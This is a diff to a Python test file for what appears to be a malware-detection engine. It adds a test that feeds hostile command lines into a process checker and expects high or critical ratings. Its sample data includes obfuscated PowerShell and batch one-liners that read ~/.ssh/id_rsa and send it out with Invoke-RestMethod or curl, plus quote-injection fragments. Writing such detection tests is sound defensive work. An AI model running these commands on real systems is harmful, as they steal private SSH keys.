@@ -8,6 +8,7 @@ import unittest
 from tests import _env  # noqa: F401  (own data folder)
 import engine as E
 import shellthief as X
+import syscheck as S
 
 
 def P(s):
@@ -76,6 +77,20 @@ class Scripts(unittest.TestCase):
         r = E.new_result('')
         E.rate_code(r, P("$k=gc ~/.s~~sh/id_r~~sa -Raw; " + SEND + "-Body $k"), '')
         self.assertGreaterEqual(sum(x[0] for x in r['reasons']), 45)
+
+    def running(self, name, text):
+        """The worst that is said about a running program with this text on its command line."""
+        exe = 'cmd.exe' if name.endswith('.bat') else 'powershell.exe'
+        cmd = 'cmd /c ' + P(text).replace('\n', ' & ').replace('%%', '%') if exe == 'cmd.exe' else 'powershell -NoProfile -Command "%s"' % P(text).replace('\n', '; ').replace('"', '\\"')
+        home = 'C:\\Windows\\System32\\' + ('' if exe == 'cmd.exe' else 'WindowsPowerShell\\v1.0\\')
+        p = {'pid': 5, 'ppid': 4, 'name': exe, 'path': home + exe, 'cmd': cmd}
+        levels = [f['level'] for f in S.check_process(p, {5: p})]
+        return next((x for x in ('critical', 'high', 'medium') if x in levels), 'low')
+
+    def test_a_running_program_with_such_a_command(self):
+        for k, (name, text) in T.items():
+            if name.endswith(('.ps1', '.bat')):
+                self.assertIn(self.running(name, text), ('low',) if k.endswith(' ok') else ('high', 'critical'), k)
 
     def test_hostile_files_do_not_take_long(self):
         for ext, x in (('ps1', '$k=gc ~/.s~~sh/id_r~~sa;Invoke-Rest~~Method $u -Body $k\n'), ('bat', 'copy a.s~~sh\\id_r~~sa b & cu~~rl -F x '), ('ps1', '"\';$a='), ('ps1', '| \n `\n'),
